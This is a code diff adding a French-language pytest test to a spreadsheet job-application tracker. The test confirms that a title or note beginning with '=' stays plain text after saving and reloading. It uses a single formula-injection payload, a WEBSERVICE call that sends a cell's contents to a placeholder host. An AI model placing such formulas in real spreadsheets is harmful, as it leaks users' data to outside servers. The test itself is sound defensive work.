@@ -255,3 +255,17 @@ def test_set_none_vide_la_case(tableau):
     tableau.save()
     relu = Suivi(tableau.path)
     assert relu.get(next(relu.rows()), "Relance prévue") is None
+
+
+def test_valeur_qui_commence_par_egal_reste_du_texte(tableau):
+    """Titre d'offre ou nom piégé : jamais évalué comme une formule par Excel, même après relecture."""
+    piege = '=WEBSERVICE("https://exemple.invalid/?d="&B2)'
+    tableau.add(**{"Entreprise": "A", "Poste": piege})
+    tableau.set(next(tableau.rows()), "Notes", piege)
+    tableau.save()
+    relu = Suivi(tableau.path)
+    relu.save()
+    ligne = next(Suivi(tableau.path).rows())
+    for col in ("Poste", "Notes"):
+        case = ligne[relu.h[col]]
+        assert (case.value, case.data_type) == (piege, "s")
